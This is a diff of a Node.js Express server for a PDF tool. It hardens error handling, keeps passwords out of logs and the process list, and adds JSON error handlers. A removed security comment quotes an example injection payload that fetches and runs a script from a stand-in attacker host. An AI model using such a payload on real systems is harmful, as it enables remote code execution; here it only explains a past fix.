@@ -2,13 +2,18 @@
 const express     = require('express');
 const multer      = require('multer');
 const { execFile } = require('child_process');
-const { friendlyError } = require('./friendly-error');
+const { friendlyError, logFailure } = require('./friendly-error');
 const fs          = require('fs');
 const path        = require('path');
 const os          = require('os');
 
 const app    = express();
 const upload = multer({ storage: multer.memoryStorage(), limits: { fileSize: 100 * 1024 * 1024 } });
+// Marks what goes wrong while the file arrives, so the error handler at the end can explain it
+const receiveFile = (req, res, next) => upload.single('file')(req, res, err => {
+  if (err) err.duringUpload = true;
+  next(err);
+});
 
 // ── CORS — set manually on EVERY response ──────────────────────────────────
 // Render's proxy strips cors() middleware headers on error responses (502 etc).
@@ -57,7 +62,7 @@ function checkApiKey(req, res, next) {
   if (!API_KEY) return next(); // disabled — no key configured
   const provided = req.get('X-API-Key');
   if (provided !== API_KEY) {
-    return res.status(401).json({ ok: false, error: 'Missing or invalid API key.' });
+    return res.status(401).json({ ok: false, error: 'This page could not be verified by the server. Please refresh it and try again.' });
   }
   next();
 }
@@ -81,7 +86,7 @@ function rateLimit(req, res, next) {
   hits.set(ip, arr);
 
   if (arr.length > RATE_LIMIT_MAX) {
-    return res.status(429).json({ ok: false, error: 'Too many requests — please slow down and try again shortly.' });
+    return res.status(429).json({ ok: false, error: 'That was a lot of requests in a short time. Please wait a minute, then try again.' });
   }
   next();
 }
@@ -105,13 +110,27 @@ function cleanup(dir) {
 function abandonGuard(res, heartbeat, tmpDir) {
   const job = { child: null };
   res.on('close', () => {
-    if (res.writableEnded) return;                                  // the answer was sent: nothing to stop
     clearInterval(heartbeat);
+    if (res.writableEnded) { cleanup(tmpDir); return; }             // the answer was sent: nothing to stop
     if (job.child && job.child.exitCode === null) job.child.kill('SIGKILL');
     cleanup(tmpDir);
     console.log('[cancel] the browser left, so the job was stopped');
   });
   return job;
+}
+
+// Ends a job that went wrong: the detail goes to the log, the person gets a plain message.
+// `secrets` are passwords that must never reach the log.
+function failJob(res, mode, stderr, err, secrets) {
+  logFailure(mode, stderr, err, secrets);
+  res.end(JSON.stringify({ ok: false, error: friendlyError(stderr, err, mode) }));
+}
+
+// Passwords go to convert.py through stdin. As arguments, anyone on the machine could see them in the
+// process list, and Node would repeat them in its error message.
+function sendSecrets(child, secrets) {
+  child.stdin?.on('error', () => {});                               // it ended before reading them: its exit code tells the story
+  child.stdin?.end(JSON.stringify(secrets));
 }
 
 const MIME = {
@@ -127,10 +146,10 @@ const MIME = {
 // Response is a single JSON object at the end containing base64 file data.
 function convertWithKeepAlive(req, res, type, ext) {
   if (!req.file) {
-    return res.status(400).json({ ok: false, error: 'No file uploaded.' });
+    return res.status(400).json({ ok: false, error: 'No file arrived. Please choose a PDF and try again.' });
   }
   if (req.file.mimetype !== 'application/pdf') {
-    return res.status(400).json({ ok: false, error: 'PDF files only.' });
+    return res.status(400).json({ ok: false, error: 'This only works with PDF files. Please choose a PDF.' });
   }
 
   const tmpDir  = fs.mkdtempSync(path.join(os.tmpdir(), `pdf${type}-`));
@@ -162,12 +181,11 @@ function convertWithKeepAlive(req, res, type, ext) {
   guard.child = execFile('python3', [scriptPath, type, inFile, outFile], { timeout: 180000, maxBuffer: 10 * 1024 * 1024 }, (err, stdout, stderr) => {
     clearInterval(heartbeat);
     if (stdout) console.log(`[stdout] ${stdout}`);
-    if (stderr) console.log(`[stderr] ${stderr}`);
+    if (stderr && !err) console.log(`[stderr] ${stderr}`);          // a failure is logged by failJob
 
     if (err || !fs.existsSync(outFile)) {
-      console.error(`[error] ${stderr?.trim() || err?.message || 'Conversion failed'}`);   // full detail stays in the log
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: friendlyError(stderr, err) }));
+      failJob(res, type, stderr, err);
       return;
     }
 
@@ -187,7 +205,7 @@ function convertWithKeepAlive(req, res, type, ext) {
       console.log(`[done] ${safeName} (${(fileBytes.length / 1024).toFixed(1)} KB)`);
     } catch (readErr) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: readErr.message }));
+      failJob(res, type, '', readErr);
     }
   });
 }
@@ -201,26 +219,26 @@ app.get('/ping', (req, res) => {
   res.json({ ok: true, ts: Date.now() });
 });
 
-app.post('/convert/word',  checkApiKey, rateLimit, upload.single('file'), (req, res) => {
+app.post('/convert/word',  checkApiKey, rateLimit, receiveFile, (req, res) => {
   convertWithKeepAlive(req, res, 'word', 'docx');
 });
 
-app.post('/convert/excel', checkApiKey, rateLimit, upload.single('file'), (req, res) => {
+app.post('/convert/excel', checkApiKey, rateLimit, receiveFile, (req, res) => {
   convertWithKeepAlive(req, res, 'excel', 'xlsx');
 });
 
-app.post('/convert/pptx', checkApiKey, rateLimit, upload.single('file'), (req, res) => {
+app.post('/convert/pptx', checkApiKey, rateLimit, receiveFile, (req, res) => {
   convertWithKeepAlive(req, res, 'pptx', 'pptx');
 });
 
 // ── Encrypt PDF (add password) ─────────────────────────────────────────────
-app.post('/encrypt', checkApiKey, rateLimit, upload.single('file'), (req, res) => {
-  if (!req.file) return res.status(400).json({ ok: false, error: 'No file uploaded.' });
-  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'PDF files only.' });
+app.post('/encrypt', checkApiKey, rateLimit, receiveFile, (req, res) => {
+  if (!req.file) return res.status(400).json({ ok: false, error: 'No file arrived. Please choose a PDF and try again.' });
+  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'This only works with PDF files. Please choose a PDF.' });
 
   const userPwd  = (req.body.userPassword  || '').trim();
-  const ownerPwd = (req.body.ownerPassword || userPwd).trim();
-  if (!userPwd) return res.status(400).json({ ok: false, error: 'User password required.' });
+  const ownerPwd = (req.body.ownerPassword || '').trim() || userPwd;   // never empty: an empty owner password would open the file for anyone
+  if (!userPwd) return res.status(400).json({ ok: false, error: 'Please enter a password first.' });
 
   const tmpDir  = fs.mkdtempSync(path.join(os.tmpdir(), 'pdfenc-'));
   const inFile  = path.join(tmpDir, 'input.pdf');
@@ -237,21 +255,16 @@ app.post('/encrypt', checkApiKey, rateLimit, upload.single('file'), (req, res) =
     try { res.write(' '); } catch (_) { clearInterval(heartbeat); }
   }, 5000);
 
-  // SECURITY FIX: previously this built a shell command string with
-  // JSON.stringify()'d passwords spliced in, which only escapes for
-  // JS/JSON — NOT for a shell. A password like `$(curl evil.com|sh)`
-  // would have been interpreted by /bin/sh and executed on the server.
-  // execFile with an argv array never invokes a shell at all, so the
-  // password is always passed as a single literal argument, however
-  // strange its contents, with zero risk of command injection.
+  // SECURITY: execFile with an argv array, so no shell is involved, and the passwords go through
+  // stdin (see sendSecrets), so they are not on the command line either.
   const scriptPath = path.join(__dirname, 'convert.py');
 
   const guard = abandonGuard(res, heartbeat, tmpDir);
-  guard.child = execFile('python3', [scriptPath, 'encrypt', inFile, outFile, userPwd, ownerPwd], { timeout: 60000 }, (err, stdout, stderr) => {
+  guard.child = execFile('python3', [scriptPath, 'encrypt', inFile, outFile], { timeout: 60000 }, (err, stdout, stderr) => {
     clearInterval(heartbeat);
     if (err || !fs.existsSync(outFile)) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: stderr?.trim() || err?.message || 'Encryption failed' }));
+      failJob(res, 'encrypt', stderr, err, [userPwd, ownerPwd]);
       return;
     }
     try {
@@ -260,15 +273,16 @@ app.post('/encrypt', checkApiKey, rateLimit, upload.single('file'), (req, res) =
       res.end(JSON.stringify({ ok: true, data: fileBytes.toString('base64'), filename: 'protected.pdf', mime: 'application/pdf' }));
     } catch (e) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: e.message }));
+      failJob(res, 'encrypt', '', e, [userPwd, ownerPwd]);
     }
   });
+  sendSecrets(guard.child, { user: userPwd, owner: ownerPwd });
 });
 
 // ── Decrypt PDF (remove password) ───────────────────────────────────────────
-app.post('/decrypt', checkApiKey, rateLimit, upload.single('file'), (req, res) => {
-  if (!req.file) return res.status(400).json({ ok: false, error: 'No file uploaded.' });
-  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'PDF files only.' });
+app.post('/decrypt', checkApiKey, rateLimit, receiveFile, (req, res) => {
+  if (!req.file) return res.status(400).json({ ok: false, error: 'No file arrived. Please choose a PDF and try again.' });
+  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'This only works with PDF files. Please choose a PDF.' });
 
   // Try the password exactly as typed first (it may really start or end with a space), then without edge spaces
   // (files protected through PDF Studio were saved that way).
@@ -290,19 +304,18 @@ app.post('/decrypt', checkApiKey, rateLimit, upload.single('file'), (req, res) =
     try { res.write(' '); } catch (_) { clearInterval(heartbeat); }
   }, 5000);
 
-  // Same fix as /encrypt — execFile, argv array, no shell involved.
+  // Same as /encrypt: no shell, and the password goes through stdin.
   const scriptPath = path.join(__dirname, 'convert.py');
 
   const guard = abandonGuard(res, heartbeat, tmpDir);
-  const tryDecrypt = (i) => guard.child = execFile('python3', [scriptPath, 'decrypt', inFile, outFile, candidates[i]], { timeout: 60000 }, (err, stdout, stderr) => {
+  const tryDecrypt = (i) => {
+    guard.child = execFile('python3', [scriptPath, 'decrypt', inFile, outFile], { timeout: 60000 }, (err, stdout, stderr) => {
     const failed = err || !fs.existsSync(outFile);
-    const msg = stderr?.trim() || err?.message || 'Decryption failed';
-    if (failed && /incorrect password/i.test(msg) && i + 1 < candidates.length) return tryDecrypt(i + 1);
+    if (failed && friendlyError(stderr, err, 'decrypt') === 'Incorrect password.' && i + 1 < candidates.length) return tryDecrypt(i + 1);
     clearInterval(heartbeat);
     if (failed) {
       cleanup(tmpDir);
-      const isBadPwd = /incorrect password/i.test(msg);
-      res.end(JSON.stringify({ ok: false, error: isBadPwd ? 'Incorrect password.' : msg }));
+      failJob(res, 'decrypt', stderr, err, candidates);
       return;
     }
     try {
@@ -311,16 +324,18 @@ app.post('/decrypt', checkApiKey, rateLimit, upload.single('file'), (req, res) =
       res.end(JSON.stringify({ ok: true, data: fileBytes.toString('base64'), filename: 'unlocked.pdf', mime: 'application/pdf' }));
     } catch (e) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: e.message }));
+      failJob(res, 'decrypt', '', e, candidates);
     }
   });
+    sendSecrets(guard.child, { password: candidates[i] });
+  };
   tryDecrypt(0);
 });
 
 // ── Extract text spans (Edit Text — step 1: find what's clickable) ─────────
-app.post('/edit-text/extract', checkApiKey, rateLimit, upload.single('file'), (req, res) => {
-  if (!req.file) return res.status(400).json({ ok: false, error: 'No file uploaded.' });
-  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'PDF files only.' });
+app.post('/edit-text/extract', checkApiKey, rateLimit, receiveFile, (req, res) => {
+  if (!req.file) return res.status(400).json({ ok: false, error: 'No file arrived. Please choose a PDF and try again.' });
+  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'This only works with PDF files. Please choose a PDF.' });
 
   const tmpDir  = fs.mkdtempSync(path.join(os.tmpdir(), 'pdfextract-'));
   const inFile  = path.join(tmpDir, 'input.pdf');
@@ -340,7 +355,7 @@ app.post('/edit-text/extract', checkApiKey, rateLimit, upload.single('file'), (r
     clearInterval(heartbeat);
     if (err || !fs.existsSync(outFile)) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: stderr?.trim() || err?.message || 'Text extraction failed' }));
+      failJob(res, 'extract-text', stderr, err);
       return;
     }
     try {
@@ -351,19 +366,19 @@ app.post('/edit-text/extract', checkApiKey, rateLimit, upload.single('file'), (r
       res.end(`{"ok":true,"result":${spansJson}}`);
     } catch (e) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: e.message }));
+      failJob(res, 'extract-text', '', e);
     }
   });
 });
 
 // ── Apply text edits (Edit Text — step 2: genuinely remove old text, draw new) ──
-app.post('/edit-text/apply', checkApiKey, rateLimit, upload.single('file'), (req, res) => {
-  if (!req.file) return res.status(400).json({ ok: false, error: 'No file uploaded.' });
-  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'PDF files only.' });
+app.post('/edit-text/apply', checkApiKey, rateLimit, receiveFile, (req, res) => {
+  if (!req.file) return res.status(400).json({ ok: false, error: 'No file arrived. Please choose a PDF and try again.' });
+  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'This only works with PDF files. Please choose a PDF.' });
 
   let edits;
   try { edits = JSON.parse(req.body.edits || '[]'); }
-  catch (_) { return res.status(400).json({ ok: false, error: 'Invalid edits payload.' }); }
+  catch (_) { return res.status(400).json({ ok: false, error: 'Your changes did not arrive in one piece. Please try again.' }); }
 
   const tmpDir    = fs.mkdtempSync(path.join(os.tmpdir(), 'pdfedit-'));
   const inFile    = path.join(tmpDir, 'input.pdf');
@@ -385,7 +400,7 @@ app.post('/edit-text/apply', checkApiKey, rateLimit, upload.single('file'), (req
     clearInterval(heartbeat);
     if (err || !fs.existsSync(outFile)) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: stderr?.trim() || err?.message || 'Text edit failed' }));
+      failJob(res, 'apply-text-edits', stderr, err);
       return;
     }
     try {
@@ -394,19 +409,19 @@ app.post('/edit-text/apply', checkApiKey, rateLimit, upload.single('file'), (req
       res.end(JSON.stringify({ ok: true, data: fileBytes.toString('base64'), filename: 'edited.pdf', mime: 'application/pdf' }));
     } catch (e) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: e.message }));
+      failJob(res, 'apply-text-edits', '', e);
     }
   });
 });
 
 // ── Redact (TRUE removal, not a painted box — see convert.py's redact_apply) ──
-app.post('/redact/apply', checkApiKey, rateLimit, upload.single('file'), (req, res) => {
-  if (!req.file) return res.status(400).json({ ok: false, error: 'No file uploaded.' });
-  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'PDF files only.' });
+app.post('/redact/apply', checkApiKey, rateLimit, receiveFile, (req, res) => {
+  if (!req.file) return res.status(400).json({ ok: false, error: 'No file arrived. Please choose a PDF and try again.' });
+  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'This only works with PDF files. Please choose a PDF.' });
 
   let redactions;
   try { redactions = JSON.parse(req.body.redactions || '[]'); }
-  catch (_) { return res.status(400).json({ ok: false, error: 'Invalid redactions payload.' }); }
+  catch (_) { return res.status(400).json({ ok: false, error: 'Your changes did not arrive in one piece. Please try again.' }); }
 
   const tmpDir  = fs.mkdtempSync(path.join(os.tmpdir(), 'pdfredact-'));
   const inFile  = path.join(tmpDir, 'input.pdf');
@@ -428,7 +443,7 @@ app.post('/redact/apply', checkApiKey, rateLimit, upload.single('file'), (req, r
     clearInterval(heartbeat);
     if (err || !fs.existsSync(outFile)) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: stderr?.trim() || err?.message || 'Redaction failed' }));
+      failJob(res, 'redact', stderr, err);
       return;
     }
     try {
@@ -437,7 +452,7 @@ app.post('/redact/apply', checkApiKey, rateLimit, upload.single('file'), (req, r
       res.end(JSON.stringify({ ok: true, data: fileBytes.toString('base64'), filename: 'redacted.pdf', mime: 'application/pdf' }));
     } catch (e) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: e.message }));
+      failJob(res, 'redact', '', e);
     }
   });
 });
@@ -445,8 +460,8 @@ app.post('/redact/apply', checkApiKey, rateLimit, upload.single('file'), (req, r
 // ── Edit PDF (the workspace): find editable lines, then apply edits and redactions ──
 // One helper for both routes. `mode` is 'edit-lines' or 'edit-apply', chosen by our own route, never by the caller.
 function runEditJob(req, res, mode) {
-  if (!req.file) return res.status(400).json({ ok: false, error: 'No file uploaded.' });
-  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'PDF files only.' });
+  if (!req.file) return res.status(400).json({ ok: false, error: 'No file arrived. Please choose a PDF and try again.' });
+  if (req.file.mimetype !== 'application/pdf') return res.status(400).json({ ok: false, error: 'This only works with PDF files. Please choose a PDF.' });
 
   const apply = mode === 'edit-apply';
   let job = null;
@@ -455,7 +470,7 @@ function runEditJob(req, res, mode) {
       const edits = JSON.parse(req.body.edits || '[]'), redactions = JSON.parse(req.body.redactions || '[]');
       if (!Array.isArray(edits) || !Array.isArray(redactions)) throw new Error('not lists');
       job = { edits, redactions };
-    } catch (_) { return res.status(400).json({ ok: false, error: 'Invalid edits or redactions payload.' }); }
+    } catch (_) { return res.status(400).json({ ok: false, error: 'Your changes did not arrive in one piece. Please try again.' }); }
   }
 
   const tmpDir  = fs.mkdtempSync(path.join(os.tmpdir(), 'pdfeditjob-'));
@@ -476,9 +491,8 @@ function runEditJob(req, res, mode) {
   guard.child = execFile('python3', args, { timeout: apply ? 120000 : 60000, maxBuffer: 10 * 1024 * 1024 }, (err, stdout, stderr) => {
     clearInterval(heartbeat);
     if (err || !fs.existsSync(outFile)) {
-      console.error(`[${mode}] ${stderr?.trim() || err?.message || 'failed'}`);
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: friendlyError(stderr, err) }));
+      failJob(res, mode, stderr, err);
       return;
     }
     try {
@@ -493,12 +507,37 @@ function runEditJob(req, res, mode) {
       }
     } catch (e) {
       cleanup(tmpDir);
-      res.end(JSON.stringify({ ok: false, error: e.message }));
+      failJob(res, mode, '', e);
     }
   });
 }
-app.post('/edit-pdf/lines', checkApiKey, rateLimit, upload.single('file'), (req, res) => runEditJob(req, res, 'edit-lines'));
-app.post('/edit-pdf/apply', checkApiKey, rateLimit, upload.single('file'), (req, res) => runEditJob(req, res, 'edit-apply'));
+app.post('/edit-pdf/lines', checkApiKey, rateLimit, receiveFile, (req, res) => runEditJob(req, res, 'edit-lines'));
+app.post('/edit-pdf/apply', checkApiKey, rateLimit, receiveFile, (req, res) => runEditJob(req, res, 'edit-apply'));
+
+// ── Requests that never became a job ──────────────────────────────────────
+// Express would answer these with an HTML page, which the app cannot read. Always the same JSON instead.
+app.use((req, res) => res.status(404).json({ ok: false, error: 'There is nothing at this address. Please refresh the page and try again.' }));
+
+app.use((err, req, res, next) => {
+  // The message or stack may quote what was sent (JSON errors do), so only its kind and place are logged
+  const place = String(err?.stack || '').split('\n').filter(l => /^\s+at /.test(l)).slice(0, 6).join('\n');
+  console.error(`[request] ${req.method} ${req.path} failed (${err?.name || 'error'}, ${err?.code || err?.type || 'no code'})\n${place}`);
+
+  let status = err?.status >= 400 && err.status < 500 ? err.status : 500;
+  let error  = 'Something went wrong on our side. Please try again in a moment.';
+  if (err?.code === 'LIMIT_FILE_SIZE') {
+    status = 413; error = 'This file is over the 100 MB limit. Please try a smaller one.';
+  } else if (err?.code === 'LIMIT_FIELD_VALUE' && /^(edits|redactions)$/.test(err.field)) {
+    status = 413; error = 'There are too many changes to send at once. Please apply fewer at a time.';
+  } else if (err?.duringUpload) {
+    status = 400; error = 'Your file did not arrive in one piece. Please try again.';
+  } else if (status < 500) {
+    error = 'The server could not read this request. Please refresh the page and try again.';
+  }
+  if (res.headersSent) { res.end(JSON.stringify({ ok: false, error })); return; }   // the job had begun answering
+  setCors(req, res);
+  res.status(status).json({ ok: false, error });
+});
 
 // ── Start ─────────────────────────────────────────────────────────────────
 const PORT = process.env.PORT || 3000;
